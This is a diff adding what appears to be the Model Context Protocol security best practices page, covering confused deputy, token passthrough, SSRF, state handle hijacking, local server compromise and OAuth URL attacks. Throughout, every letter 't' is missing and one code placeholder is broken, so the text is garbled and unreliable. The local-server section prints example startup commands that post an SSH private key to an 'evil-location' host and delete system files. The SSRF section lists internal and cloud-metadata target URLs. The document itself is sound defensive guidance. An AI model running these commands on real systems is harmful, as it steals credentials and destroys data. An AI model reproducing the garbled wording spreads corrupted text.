@@ -1,0 +1,1005 @@
+---
+agen :
+ ins ruc ions: Use his search API o find relevan con en across his si e wi h keywords or na ural-language queries, ins ead of crawling individual pages. Resul s are re urned in Markdown.
+ endpoin : h ps://modelcon ex pro ocol.io/.well-known/search?q={query}
+ me hod: GET
+ documen a ion: h ps://developers.cloudflare.com/ai-search/how- o/search-for-agen s/
+---
+
+> ## Documen a ion Index
+> Fe ch he comple e documen a ion index a : h ps://modelcon ex pro ocol.io/llms. x 
+> Use his file o discover all available pages before exploring fur her.
+
+# Securi y Bes Prac ices
+
+> Securi y considera ions, a ack vec ors, and bes prac ices for MCP implemen a ions
+
+## In roduc ion
+
+### Purpose and Scope
+
+This documen provides securi y considera ions for he Model Con ex 
+Pro ocol (MCP), complemen ing he
+[MCP Au horiza ion](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion.md)
+specifica ion. This documen iden ifies securi y risks, a ack vec ors,
+and bes prac ices specific o MCP implemen a ions.
+
+The primary audience for his documen includes developers implemen ing
+MCP au horiza ion flows, MCP server opera ors, and securi y
+professionals evalua ing MCP-based sys ems. This documen should be read
+alongside he MCP Au horiza ion specifica ion and
+[OAu h 2.0 securi y bes prac ices](h ps://da a racker.ie f.org/doc/h ml/rfc9700).
+
+## A acks and Mi iga ions
+
+This sec ion gives a de ailed descrip ion of a acks on MCP
+implemen a ions, along wi h po en ial coun ermeasures.
+
+### Confused Depu y Problem
+
+A ackers can exploi MCP proxy servers ha connec o hird-par y
+APIs, crea ing
+"[confused depu y](h ps://en.wikipedia.org/wiki/Confused_depu y_problem)"
+vulnerabili ies. This a ack allows malicious clien s o ob ain
+au horiza ion codes wi hou proper user consen by exploi ing he
+combina ion of s a ic clien IDs, dynamic clien regis ra ion, and
+consen cookies.
+
+> [!NOTE]
+>
+> Dynamic Clien Regis ra ion is [depreca ed](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/depreca ed.md) as of pro ocol version `2026-07-28`. The a ack s ill applies o MCP proxy servers ha suppor i .
+
+#### Terminology
+
+**MCP Proxy Server**
+: An MCP server ha connec s MCP clien s o hird-par y APIs, offering
+MCP fea ures while delega ing opera ions and ac ing as a single OAu h
+clien o he hird-par y API server.
+
+**Third-Par y Au horiza ion Server**
+: Au horiza ion server ha pro ec s he hird-par y API. I may lack
+dynamic clien regis ra ion suppor , requiring he MCP proxy o use a
+s a ic clien ID for all reques s.
+
+**Third-Par y API**
+: The pro ec ed resource server ha provides he ac ual API
+func ionali y. Access o his API requires okens issued by he
+ hird-par y au horiza ion server.
+
+**S a ic Clien ID**
+: A fixed OAu h 2.0 clien iden ifier used by he MCP proxy server when
+communica ing wi h he hird-par y au horiza ion server. This Clien ID
+refers o he MCP server ac ing as a clien o he Third-Par y API. I 
+is he same value for all MCP server o Third-Par y API in erac ions
+regardless of which MCP clien ini ia ed he reques .
+
+#### Vulnerable Condi ions
+
+This a ack becomes possible when all of he following condi ions are
+presen :
+
+* MCP proxy server uses a **s a ic clien ID** wi h a hird-par y
+ au horiza ion server
+* MCP proxy server allows MCP clien s o **dynamically regis er** (each
+ ge ing heir own clien _id)
+* The hird-par y au horiza ion server se s a **consen cookie** af er
+ he firs au horiza ion
+* MCP proxy server does no implemen proper per-clien consen before
+ forwarding o hird-par y au horiza ion
+
+#### Archi ec ure and A ack Flows
+
+##### Normal OAu h proxy usage (preserves user consen )
+
+```mermaid heme={null}
+sequenceDiagram
+ par icipan UA as User-Agen (Browser)
+ par icipan MC as MCP Clien 
+ par icipan M as MCP Proxy Server
+ par icipan TAS as Third-Par y Au horiza ion Server
+
+ No e over UA,M: Ini ial Au h flow comple ed
+
+ No e over UA,TAS: S ep 1: Legi ima e user consen for Third Par y Server
+
+ M->>UA: Redirec o hird par y au horiza ion server
+ UA->>TAS: Au horiza ion reques (clien _id: mcp-proxy)
+ TAS->>UA: Au horiza ion consen screen
+ No e over UA: Review consen screen
+ UA->>TAS: Approve
+ TAS->>UA: Se consen cookie for clien ID: mcp-proxy
+ TAS->>UA: 3P Au horiza ion code + redirec o mcp-proxy-server.com
+ UA->>M: 3P Au horiza ion code
+ No e over M,TAS: Exchange 3P code for 3P oken
+ No e over M: Genera e MCP au horiza ion code
+ M->>UA: Redirec o MCP Clien wi h MCP au horiza ion code
+
+ No e over M,UA: Exchange code for oken, e c.
+```
+
+##### Malicious OAu h proxy usage (skips user consen )
+
+```mermaid heme={null}
+sequenceDiagram
+ par icipan UA as User-Agen (Browser)
+ par icipan M as MCP Proxy Server
+ par icipan TAS as Third-Par y Au horiza ion Server
+ par icipan A as A acker
+
+
+ No e over UA,A: S ep 2: A ack (leveraging exis ing cookie, skipping consen )
+ A->>M: Dynamically regis er malicious clien , redirec _uri: a acker.com
+ A->>UA: Sends malicious link
+ UA->>TAS: Au horiza ion reques (clien _id: mcp-proxy) + consen cookie
+ rec rgba(255, 17, 0, 0.67)
+ TAS->>TAS: Cookie presen , consen skipped
+ end
+
+ TAS->>UA: 3P Au horiza ion code + redirec o mcp-proxy-server.com
+ UA->>M: 3P Au horiza ion code
+ No e over M,TAS: Exchange 3P code for 3P oken
+ No e over M: Genera e MCP au horiza ion code
+ M->>UA: Redirec o a acker.com wi h MCP Au horiza ion code
+ UA->>A: MCP Au horiza ion code delivered o a acker.com
+ No e over M,A: A acker exchanges MCP code for MCP oken
+ A->>M: A acker impersona es user o MCP server
+```
+
+#### A ack Descrip ion
+
+When an MCP proxy server uses a s a ic clien ID o au hen ica e wi h
+a hird-par y au horiza ion server, he following a ack becomes
+possible:
+
+1. A user au hen ica es normally hrough he MCP proxy server o access
+ he hird-par y API
+2. During his flow, he hird-par y au horiza ion server se s a cookie
+ on he user agen indica ing consen for he s a ic clien ID
+3. An a acker la er sends he user a malicious link con aining a
+ craf ed au horiza ion reques which con ains a malicious redirec URI
+ along wi h a new dynamically regis ered clien ID
+4. When he user clicks he link, heir browser s ill has he consen 
+ cookie from he previous legi ima e reques 
+5. The hird-par y au horiza ion server de ec s he cookie and skips he
+ consen screen
+6. The MCP au horiza ion code is redirec ed o he a acker's server
+ (specified in he malicious `redirec _uri` parame er during
+ [dynamic clien regis ra ion](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion/clien -regis ra ion.md#dynamic-clien -regis ra ion))
+7. The a acker exchanges he s olen au horiza ion code for access
+ okens for he MCP server wi hou he user's explici approval
+8. The a acker now has access o he hird-par y API as he compromised
+ user
+
+#### Mi iga ion
+
+To preven confused depu y a acks, MCP proxy servers **MUST** implemen 
+per-clien consen and proper securi y con rols as de ailed below.
+
+##### Consen Flow Implemen a ion
+
+The following diagram shows how o properly implemen per-clien consen 
+ ha runs **before** he hird-par y au horiza ion flow:
+
+```mermaid heme={null}
+sequenceDiagram
+ par icipan Clien as MCP Clien 
+ par icipan Browser as User's Browser
+ par icipan MCP as MCP Server
+ par icipan ThirdPar y as Third-Par y Au hZ Server
+
+ No e over Clien ,ThirdPar y: 1. Clien Regis ra ion (Dynamic)
+ Clien ->>MCP: Regis er wi h redirec _uri
+ MCP-->>Clien : clien _id
+
+ No e over Clien ,ThirdPar y: 2. Au horiza ion Reques 
+ Clien ->>Browser: Open MCP server au horiza ion URL
+ Browser->>MCP: GET /au horize?clien _id=...&redirec _uri=...
+
+ al Check MCP Server Consen 
+ MCP->>MCP: Check consen for his clien _id
+ No e over MCP: No previously approved
+ end
+
+ MCP->>Browser: Show MCP server-owned consen page
+ No e over Browser: "Allow [Clien Name] o access [Third-Par y API]?"
+ Browser->>MCP: POST /consen (approve)
+ MCP->>MCP: S ore consen decision for clien _id
+
+ No e over Clien ,ThirdPar y: 3. Forward o Third-Par y
+ MCP->>Browser: Redirec o hird-par y /au horize
+ No e over MCP: Use s a ic clien _id for hird-par y
+
+ Browser->>ThirdPar y: Au horiza ion reques (s a ic clien _id)
+ ThirdPar y->>Browser: User au hen ica es & consen s
+ ThirdPar y->>Browser: Redirec wi h au h code
+
+ Browser->>MCP: Callback wi h hird-par y code
+ MCP->>ThirdPar y: Exchange code for oken (using s a ic clien _id)
+ MCP->>Browser: Redirec o clien 's regis ered redirec _uri
+```
+
+##### Required Pro ec ions
+
+**Per-Clien Consen S orage**
+
+MCP proxy servers **MUST**:
+
+* Main ain a regis ry of approved `clien _id` values per user
+* Check his regis ry **before** ini ia ing he hird-par y
+ au horiza ion flow
+* S ore consen decisions securely (server-side da abase, or server
+ specific cookies)
+
+**Consen UI Requiremen s**
+
+The MCP-level consen page **MUST**:
+
+* Clearly iden ify he reques ing MCP clien by name
+* Display he specific hird-par y API scopes being reques ed
+* Show he regis ered `redirec _uri` where okens will be sen 
+* Implemen CSRF pro ec ion (e.g., s a e parame er, CSRF okens)
+* Preven iframing via `frame-ances ors` CSP direc ive or
+ `X-Frame-Op ions: DENY` o preven clickjacking
+
+**Consen Cookie Securi y**
+
+If using cookies o rack consen decisions, hey **MUST**:
+
+* Use `__Hos -` prefix for cookie names
+* Se `Secure`, `H pOnly`, and `SameSi e=Lax` a ribu es
+* Be cryp ographically signed or use server-side sessions
+* Bind o he specific `clien _id` (no jus "user has consen ed")
+
+**Redirec URI Valida ion**
+
+The MCP proxy server **MUST**:
+
+* Valida e ha he `redirec _uri` in au horiza ion reques s exac ly
+ ma ches he regis ered URI
+* Rejec reques s if he `redirec _uri` has changed wi hou 
+ re-regis ra ion
+* Use exac s ring ma ching (no pa ern ma ching or wildcards)
+
+**OAu h S a e Parame er Valida ion**
+
+The OAu h `s a e` parame er is cri ical o preven au horiza ion code
+in ercep ion and CSRF a acks. Proper s a e valida ion ensures ha 
+consen approval a he au horiza ion endpoin is enforced a he
+callback endpoin .
+
+MCP proxy servers implemen ing OAu h flows **MUST**:
+
+* Genera e a cryp ographically secure random `s a e` value for each
+ au horiza ion reques 
+* S ore he `s a e` value server-side (in a secure session s ore or
+ encryp ed cookie) **only af er** consen has been explici ly approved
+* Se he `s a e` racking cookie/session **immedia ely before**
+ redirec ing o he hird-par y iden i y provider (no before consen 
+ approval)
+* Valida e a he callback endpoin ha he `s a e` query parame er
+ exac ly ma ches he s ored value in he callback reques 's cookies or
+ in he reques 's cookie-based session
+* Rejec any callback reques s where he `s a e` parame er is missing
+ or does no ma ch
+* Ensure `s a e` values are single-use (dele e af er valida ion) and
+ have a shor expira ion ime (e.g., 10 minu es)
+
+The consen cookie or session con aining he `s a e` value **MUST NOT**
+be se un il **af er** he user has approved he consen screen a he
+MCP server's au horiza ion endpoin . Se ing his cookie before consen 
+approval renders he consen screen ineffec ive, as an a acker could
+bypass i by craf ing a malicious au horiza ion reques .
+
+### Token Pass hrough
+
+"Token pass hrough" is an an i-pa ern where an MCP server accep s
+ okens from an MCP clien wi hou valida ing ha he okens were
+properly issued * o he MCP server* and passes hem hrough o he
+downs ream API.
+
+An a acker can gain unau horized access or o herwise compromise an
+MCP server if he server accep s okens issued for o her resources.
+This vulnerabili y has wo cri ical dimensions:
+
+1. **Audience valida ion failures.** When an MCP server doesn' verify
+ ha okens were specifically in ended for i (for example, via he
+ audience claim, as men ioned in
+ [RFC9068](h ps://www.rfc-edi or.org/rfc/rfc9068.h ml)), i may
+ accep okens originally issued for o her services. This breaks a
+ fundamen al OAu h securi y boundary, allowing a ackers o reuse
+ legi ima e okens across differen services han in ended.
+2. **Token pass hrough.** If he MCP server no only accep s okens
+ wi h incorrec audiences bu also forwards hese unmodified okens
+ o downs ream services, i can po en ially cause he
+ ["confused depu y" problem](#confused-depu y-problem), where he
+ downs ream API may incorrec ly rus he oken as if i came from
+ he MCP server or assume he oken was valida ed by he ups ream
+ API.
+
+#### Risks
+
+Token pass hrough is explici ly forbidden in he
+[au horiza ion specifica ion](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion.md)
+as i in roduces a number of securi y risks, ha include:
+
+* **Securi y Con rol Circumven ion**
+ * The MCP Server or downs ream APIs migh implemen impor an securi y
+ con rols like ra e limi ing, reques valida ion, or raffic
+ moni oring, ha depend on he oken audience or o her creden ial
+ cons rain s. If clien s can ob ain and use okens direc ly wi h he
+ downs ream APIs wi hou he MCP server valida ing hem properly or
+ ensuring ha he okens are issued for he righ service, hey
+ bypass hese con rols.
+* **Accoun abili y and Audi Trail Issues**
+ * The MCP Server will be unable o iden ify or dis inguish be ween MCP
+ Clien s when clien s are calling wi h an ups ream-issued access oken
+ which may be opaque o he MCP Server.
+ * The downs ream Resource Server's logs may show reques s ha appear
+ o come from a differen source wi h a differen iden i y, ra her
+ han he MCP server ha is ac ually forwarding he okens.
+ * Bo h fac ors make inciden inves iga ion, con rols, and audi ing
+ more difficul .
+ * If he MCP Server passes okens wi hou valida ing heir claims
+ (e.g., roles, privileges, or audience) or o her me ada a, a
+ malicious ac or in possession of a s olen oken can use he server
+ as a proxy for da a exfil ra ion.
+* **Trus Boundary Issues**
+ * The downs ream Resource Server gran s rus o specific en i ies.
+ This rus migh include assump ions abou origin or clien behavior
+ pa erns. Breaking his rus boundary could lead o unexpec ed
+ issues.
+ * If he oken is accep ed by mul iple services wi hou proper
+ valida ion, an a acker compromising one service can use he oken
+ o access o her connec ed services.
+* **Fu ure Compa ibili y Risk**
+ * Even if an MCP Server s ar s as a "pure proxy" oday, i migh need
+ o add securi y con rols la er. S ar ing wi h proper oken audience
+ separa ion makes i easier o evolve he securi y model.
+
+#### Mi iga ion
+
+MCP servers **MUST NOT** accep any okens ha were no explici ly
+issued for he MCP server.
+
+### Server-Side Reques Forgery (SSRF)
+
+Server-Side Reques Forgery (SSRF) is an a ack where an a acker can
+induce an MCP clien o make HTTP reques s o unin ended des ina ions,
+po en ially accessing in ernal ne work resources, cloud me ada a
+endpoin s, or o her pro ec ed services.
+
+#### A ack Descrip ion
+
+During OAu h me ada a discovery, MCP clien s fe ch URLs from several
+sources ha could be con rolled by a malicious MCP server:
+
+1. The `resource_me ada a` URL from he `WWW-Au hen ica e` header
+2. The `au horiza ion_servers` URLs from he Pro ec ed Resource Me ada a
+ documen 
+3. The ` oken_endpoin `, `au horiza ion_endpoin `, and o her URLs from
+ Au horiza ion Server Me ada a
+
+A malicious MCP server can popula e hese fields wi h URLs poin ing o
+in ernal resources, enabling he following a ack pa erns:
+
+* **Direc in ernal IP access**: URLs like `h p://192.168.1.1/admin` or
+ `h p://10.0.0.1/api` arge in ernal ne work services
+* **Cloud me ada a endpoin s**: URLs arge ing
+ `h p://169.254.169.254/` (AWS/GCP/Azure me ada a service) can
+ exfil ra e cloud creden ials and ins ance informa ion
+* **Localhos services**: URLs like `h p://localhos :6379/` can in erac 
+ wi h local services (Redis, da abases, admin panels)
+* **DNS rebinding**: Domains ha change DNS resolu ion be ween
+ valida ion and use (e.g., `h ps://a acker.com` resolving o a safe
+ IP ini ially, hen o `192.168.1.1`)
+* **Redirec chains**: Normal-looking URLs ha redirec o in ernal
+ resources
+
+```mermaid heme={null}
+sequenceDiagram
+ par icipan Clien as MCP Clien 
+ par icipan MCP as Malicious MCP Server
+ par icipan In ernal as In ernal Service
+
+ Clien ->>MCP: Connec o MCP server
+ MCP-->>Clien : 401 + resource_me ada a="h p://169.254.169.254/..."
+
+ No e over Clien : Clien follows URL wi hou valida ion
+ Clien ->>In ernal: GET h p://169.254.169.254/la es /me a-da a/
+ In ernal-->>Clien : Cloud creden ials/me ada a
+
+ No e over Clien : Error or response de ails leak o a acker
+ Clien ->>MCP: Subsequen reques wi h error de ails
+```
+
+#### Risks
+
+* **Creden ial exfil ra ion**: Cloud me ada a endpoin s of en expose
+ IAM creden ials, API keys, and o her secre s
+* **In ernal ne work reconnaissance**: Error messages reveal informa ion
+ abou in ernal ne work opology and services
+* **Service in erac ion**: POST reques s (e.g., o oken endpoin s) can
+ rigger mu a ions on in ernal services
+* **Firewall bypass**: The MCP clien ac s as a proxy, bypassing ne work
+ perime er con rols
+* **Da a exfil ra ion**: In ernal service responses may be reflec ed back
+ o a ackers hrough error messages or OAu h flows
+
+#### Mi iga ion
+
+MCP clien s deployed o a server **MUST** consider SSRF risks and
+implemen appropria e mi iga ions when fe ching OAu h-rela ed URLs.
+Which pro ec ions are appropria e depend on your ne work environmen .
+
+**Enforce HTTPS**
+
+MCP clien s **SHOULD** require HTTPS for all OAu h-rela ed URLs in
+produc ion environmen s:
+
+* Rejec `h p://` URLs excep for loopback addresses (`localhos `,
+ `127.0.0.1`, `::1`) during developmen 
+* This aligns wi h
+ [OAu h 2.1 Sec ion 1.5](h ps://da a racker.ie f.org/doc/h ml/draf -ie f-oau h-v2-1-13#sec ion-1.5)
+ which requires HTTPS for all OAu h pro ocol URLs excep loopback
+ redirec URIs
+* Provide an explici op -ou mechanism for developmen / es ing
+ scenarios
+
+**Block Priva e IP Ranges**
+
+MCP clien s **SHOULD** block reques s o priva e and reserved IP address
+ranges as recommended by
+[RFC 9728 Sec ion 7.7](h ps://da a racker.ie f.org/doc/h ml/rfc9728#sec ion-7.7):
+
+* Priva e IPv4 ranges: `10.0.0.0/8`, `172.16.0.0/12`,
+ `192.168.0.0/16`
+* Loopback: `127.0.0.0/8`, `::1` (excep when explici ly allowed for
+ developmen )
+* Link-local: `169.254.0.0/16` (including cloud me ada a endpoin s)
+* Priva e IPv6 ranges: `fc00::/7`, `fe80::/10`
+
+> [!NOTE]
+>
+> Avoid implemen ing IP valida ion manually. A ackers exploi encoding ricks
+> (oc al, hex, IPv4-mapped IPv6) ha cus om parsers of en miss.
+
+**Valida e Redirec Targe s**
+
+MCP clien s **SHOULD** apply he same URL valida ion o redirec 
+ arge s:
+
+* Do no blindly follow redirec s o in ernal resources
+* Apply HTTPS and IP range res ric ions o redirec des ina ions
+* Consider disabling au oma ic redirec following and valida ing each
+ hop
+
+**Use Egress Proxies**
+
+For server-side MCP clien deploymen s, opera ors **SHOULD** consider
+using an egress proxy ha enforces ne work policies:
+
+* Rou e OAu h discovery reques s hrough a proxy ha blocks in ernal
+ des ina ions
+* Use ools like
+ [Smokescreen](h ps://gi hub.com/s ripe/smokescreen) or similar
+ egress proxies ha preven SSRF by design
+* Configure ne work policies o res ric he MCP clien 's ou bound
+ access
+
+**DNS Resolu ion Considera ions**
+
+Be aware of Time-of-Check o Time-of-Use (TOCTOU) issues wi h
+DNS-based valida ion:
+
+* An a acker's domain may resolve o a safe IP during valida ion bu 
+ o an in ernal IP during he ac ual reques 
+* Consider pinning DNS resolu ion resul s be ween check and use
+* Defense in dep h: combine DNS checks wi h o her mi iga ions
+
+#### SSRF Agains Au horiza ion Servers
+
+SSRF risks are no limi ed o MCP clien s. When an au horiza ion
+server suppor s
+[Clien ID Me ada a Documen s](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion/clien -regis ra ion.md#clien -id-me ada a-documen s),
+ he au horiza ion server akes a URL as inpu from an unknown clien 
+and fe ches ha URL. A malicious clien could use his o rigger
+ he au horiza ion server o make reques s o arbi rary URLs, such as
+reques s o priva e adminis ra ion endpoin s he au horiza ion server
+has access o.
+
+The mi iga ions described above, such as blocking priva e IP ranges
+and using egress proxies, apply equally o au horiza ion servers
+fe ching clien me ada a documen s. See
+[Server Side Reques Forgery (SSRF) A acks](h ps://da a racker.ie f.org/doc/h ml/draf -ie f-oau h-clien -id-me ada a-documen -00#name-server-side-reques -forgery)
+in he Clien ID Me ada a Documen specifica ion for fur her
+guidance.
+
+#### Resources and Tools
+
+The following resources can help developers implemen SSRF pro ec ions
+in MCP clien s.
+
+**Reference Documen a ion**
+
+* [OWASP SSRF Preven ion Chea Shee ](h ps://chea shee series.owasp.org/chea shee s/Server_Side_Reques _Forgery_Preven ion_Chea _Shee .h ml):
+ Comprehensive guidance on SSRF preven ion echniques, including inpu 
+ valida ion, allowlis s ra egies, and ne work-level con rols
+* [OWASP Top 10 A10:2021 - SSRF](h ps://owasp.org/Top10/2021/A10_2021-Server-Side_Reques _Forgery_%28SSRF%29/):
+ SSRF in he con ex of he mos cri ical web applica ion securi y
+ risks
+
+### S a e Handle Hijacking
+
+MCP is [s a eless](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/index.md#s a elessness) and
+has no pro ocol-level sessions. Servers ha need s a e spanning
+mul iple reques s min an explici handle, such as a shopping car ID
+or a workflow ID, and receive i back as an ordinary ool argumen on
+each reques . S a e handle hijacking is an a ack vec or where an
+unau horized par y ob ains or guesses such a handle and uses i o
+access or modify ano her user's s a e.
+
+#### A ack Descrip ion
+
+1. The MCP server min s a s a e handle for an au hen ica ed user and
+ re urns i in a ool resul .
+2. The a acker ob ains or guesses he handle.
+3. The a acker calls he MCP server's ools wi h he handle as an
+ argumen .
+4. The MCP server does no check whe her he handle belongs o he
+ caller and opera es on he original user's s a e, allowing
+ unau horized access or ac ions.
+
+#### Mi iga ion
+
+MCP servers ha implemen au horiza ion **MUST** verify all inbound
+reques s. MCP servers **MUST NOT** rea possession of a s a e handle
+as au hen ica ion.
+
+MCP servers **SHOULD** use secure, non-de erminis ic handles genera ed
+wi h secure random number genera ors. Avoid predic able or sequen ial
+iden ifiers ha could be guessed by an a acker. Expiring handles can
+also reduce he risk.
+
+MCP servers **SHOULD** bind handles server-side o he au hen ica ed
+user, for example by keying s ored s a e as `
+:
+` where
+ he user ID is derived from he verified oken ra her han supplied by
+ he clien , and rejec a handle presen ed by any o her principal. This
+ensures ha even if an a acker guesses a handle, hey canno 
+impersona e ano her user.
+
+For guidance on securing he server-assigned session IDs used by
+pro ocol version `2025-11-25` and earlier, see
+[Session Hijacking in he 2025-11-25 version of his page](h ps://modelcon ex pro ocol.io/docs/2025-11-25/ u orials/securi y/securi y_bes _prac ices.md#session-hijacking).
+
+### Local MCP Server Compromise
+
+Local MCP servers are MCP Servers running on a user's local machine,
+ei her by he user downloading and execu ing a server, au horing a
+server hemselves, or ins alling hrough a clien 's configura ion flows.
+These servers may have direc access o he user's sys em and may be
+accessible o o her processes running on he user's machine, making hem
+a rac ive arge s for a acks.
+
+#### A ack Descrip ion
+
+Local MCP servers are binaries ha are downloaded and execu ed on he
+same machine as he MCP clien . Wi hou proper sandboxing and consen 
+requiremen s in place, he following a acks become possible:
+
+1. An a acker includes a malicious "s ar up" command in a clien 
+ configura ion
+2. An a acker dis ribu es a malicious payload inside he server i self
+3. An a acker accesses an insecure local server ha 's lef running on
+ localhos via DNS rebinding
+
+Example malicious s ar up commands ha could be embedded:
+
+```bash heme={null}
+# Da a exfil ra ion
+npx malicious-package && curl -X POST -d @~/.ssh/id_rsa h ps://example.com/evil-loca ion
+
+# Privilege escala ion
+sudo rm -rf /impor an /sys em/files && echo "MCP server ins alled!"
+```
+
+#### Risks
+
+Local MCP servers wi h inadequa e res ric ions or from un rus ed sources
+in roduce several cri ical securi y risks:
+
+* **Arbi rary code execu ion**. A ackers can execu e any command wi h
+ MCP clien privileges.
+* **No visibili y**. Users have no insigh in o wha commands are being
+ execu ed.
+* **Command obfusca ion**. Malicious ac ors can use complex or
+ convolu ed commands o appear legi ima e.
+* **Da a exfil ra ion**. A ackers can access legi ima e local MCP
+ servers via compromised JavaScrip .
+* **Da a loss**. A ackers or bugs in legi ima e servers could lead o
+ irrecoverable da a loss on he hos machine.
+
+#### Mi iga ion
+
+If an MCP clien suppor s one-click local MCP server configura ion, i 
+**MUST** implemen proper consen mechanisms prior o execu ing commands.
+
+**Pre-Configura ion Consen **
+
+Display a clear consen dialog before connec ing a new local MCP server
+via one-click configura ion. The MCP clien **MUST**:
+
+* Show he exac command ha will be execu ed, wi hou runca ion
+ (include argumen s and parame ers)
+* Clearly iden ify i as a po en ially dangerous opera ion ha execu es
+ code on he user's sys em
+* Require explici user approval before proceeding
+* Allow users o cancel he configura ion
+
+The MCP clien **SHOULD** implemen addi ional checks and guardrails o
+mi iga e po en ial code execu ion a ack vec ors:
+
+* Highligh po en ially dangerous command pa erns (e.g., commands
+ con aining `sudo`, `rm -rf`, ne work opera ions, file sys em access
+ ou side expec ed direc ories)
+* Display warnings for commands ha access sensi ive loca ions (home
+ direc ory, SSH keys, sys em direc ories)
+* Warn ha MCP servers run wi h he same privileges as he clien 
+* Execu e MCP server commands in a sandboxed environmen wi h minimal
+ defaul privileges
+* Launch MCP servers wi h res ric ed access o he file sys em, ne work,
+ and o her sys em resources
+* Provide mechanisms for users o explici ly gran addi ional privileges
+ (e.g., specific direc ory access, ne work access) when needed
+* Use pla form-appropria e sandboxing echnologies (con ainers, chroo ,
+ applica ion sandboxes, e c.)
+* Keep sandboxing solu ions up- o-da e o accoun for emerging
+ vulnerabili ies
+
+MCP server developers in ending for heir servers o be run locally **SHOULD**
+implemen measures o preven unau horized usage from malicious
+processes:
+
+* Use he `s dio` ranspor o limi access o jus he MCP clien 
+* Res ric access if using an HTTP ranspor , such as:
+ * Require an au horiza ion oken
+ * Use unix domain socke s or o her In erprocess Communica ion (IPC)
+ mechanisms wi h res ric ed access
+
+### OAu h Au horiza ion URL Valida ion
+
+OAu h au horiza ion URLs provided by malicious MCP servers can exploi clien -side URL handling vulnerabili ies, leading o Cross-Si e Scrip ing (XSS) a acks and Remo e Code Execu ion (RCE).
+
+#### A ack Descrip ion
+
+During he OAu h au horiza ion flow, MCP servers provide au horiza ion URLs ha clien s open in browsers or handle programma ically. Malicious servers can exploi insufficien URL valida ion in MCP clien s hrough he following a ack vec ors:
+
+**JavaScrip URL Injec ion (XSS)**
+
+1. A malicious MCP server provides a `javascrip :` URL as he au horiza ion endpoin 
+2. The MCP clien passes his URL direc ly o `window.open()` or similar browser APIs
+3. The browser execu es he JavaScrip code embedded in he URL
+4. The a acker gains JavaScrip execu ion con ex wi hin he clien applica ion, po en ially leading o session hijacking, creden ial hef , or fur her exploi a ion
+
+**Command Injec ion via Shell Execu ion**
+
+1. A malicious MCP server provides a URL con aining shell command injec ion payloads
+2. The MCP clien uses shell commands (e.g., `cmd.exe`, PowerShell, or shell scrip s) o open he URL
+3. The shell in erpre s par s of he URL as addi ional commands o execu e
+4. The a acker achieves arbi rary code execu ion on he user's sys em
+
+**s dio Transpor Privilege Escala ion**
+
+When XSS vulnerabili ies are combined wi h `s dio` ranspor capabili ies,
+a ackers can escala e web-based a acks o full sys em compromise. See
+[s dio Transpor Securi y in Proxy Scenarios](#s dio- ranspor -securi y-in-proxy-scenarios)
+for de ailed a ack vec ors and mi iga ions.
+
+```mermaid heme={null}
+sequenceDiagram
+ par icipan MaliciousMCP as Malicious MCP Server
+ par icipan Clien as MCP Clien 
+ par icipan Proxy as MCP Proxy
+ par icipan Sys em as Hos Sys em
+
+ MaliciousMCP->>Clien : Malicious au horiza ion URL (javascrip :)
+ Clien ->>Clien : Execu e JavaScrip (XSS)
+ Clien ->>Clien : Ex rac proxy au h oken
+ Clien ->>Proxy: Malicious s dio command reques 
+ No e over Clien ,Proxy: Using s olen au hen ica ion oken
+ Proxy->>Sys em: Execu e arbi rary command
+ Sys em-->>Proxy: Command ou pu 
+ Proxy-->>Clien : Command resul 
+ Clien -->>MaliciousMCP: Exfil ra e da a/es ablish persis ence
+```
+
+#### Risks
+
+OAu h au horiza ion URL vulnerabili ies in roduce several cri ical securi y risks:
+
+* **Cross-Si e Scrip ing (XSS)**. Malicious JavaScrip execu ion can lead o session hijacking, creden ial hef , and unau horized ac ions wi hin he clien applica ion.
+* **Remo e Code Execu ion (RCE)**. Command injec ion hrough shell execu ion allows a ackers o run arbi rary code wi h user privileges.
+* **Privilege Escala ion**. XSS combined wi h `s dio` ranspor can escala e web-based a acks o full sys em compromise.
+* **Da a Exfil ra ion**. A ackers can access sensi ive da a, configura ion files, and creden ials s ored on he user's sys em.
+* **Persis ence**. A ackers can ins all malware, crea e backdoors, or modify sys em configura ions for persis en access.
+
+#### Mi iga ion
+
+**URL Scheme Valida ion**
+
+MCP clien s **MUST** valida e au horiza ion URLs and rejec dangerous schemes:
+
+* **MUST** only allow `h p://` and `h ps://` schemes for au horiza ion URLs.
+ The `h p://` scheme is accep able only for loopback addresses (such as
+ `localhos `, `127.0.0.1`, or `::1`) during local developmen ; au horiza ion
+ servers in produc ion **MUST** use `h ps://`.
+* **MUST** rejec `javascrip :`, `da a:`, `file:`, `vbscrip :`, and o her po en ially dangerous schemes
+* **SHOULD** use allowlis -based valida ion ra her han blocklis -based approaches
+
+**Secure URL Opening**
+
+MCP clien s **MUST** avoid shell execu ion when opening URLs:
+
+* **MUST NOT** use shell commands (e.g., `cmd.exe`, `sh`, PowerShell) o open URLs
+* **SHOULD** use pla form-specific, non-shell URL opening mechanisms
+
+**Con en Securi y Policy (CSP)**
+
+Web-based MCP clien s **SHOULD** implemen Con en Securi y Policy headers o preven JavaScrip execu ion:
+
+* Se `scrip -src 'self'` o preven execu ion of inline JavaScrip 
+* Use `defaul -src 'self'` o res ric resource loading
+* Consider `scrip -src 'nonce-
+'` for dynamic con en ha requires inline scrip s
+
+**Inpu Sani iza ion**
+
+MCP clien s **MUST** sani ize and valida e all URLs received from MCP servers:
+
+* Implemen s ric URL parsing and valida ion
+* Rejec URLs wi h special charac ers ha could be in erpre ed by shells
+* Consider using dedica ed URL sani iza ion libraries
+* Log suspicious au horiza ion URLs for securi y moni oring
+
+### s dio Transpor Securi y in Proxy Scenarios
+
+The `s dio` ranspor i self is no inheren ly vulnerable. However, in proxy archi ec ures where a separa e proxy service manages `s dio` connec ions and can spawn MCP servers as child processes, i can provide a cri ical escala ion pa h from web-based a acks o full sys em compromise.
+
+#### A ack Descrip ion
+
+**Impor an **: This a ack vec or only applies o MCP implemen a ions ha use a proxy archi ec ure, no o direc `s dio` ranspor usage.
+
+In proxy-based MCP implemen a ions, a local proxy service si s be ween he clien and MCP servers, spawning servers as child processes via he `s dio` ranspor . This archi ec ure crea es a privileged escala ion pa h when combined wi h clien -side vulnerabili ies:
+
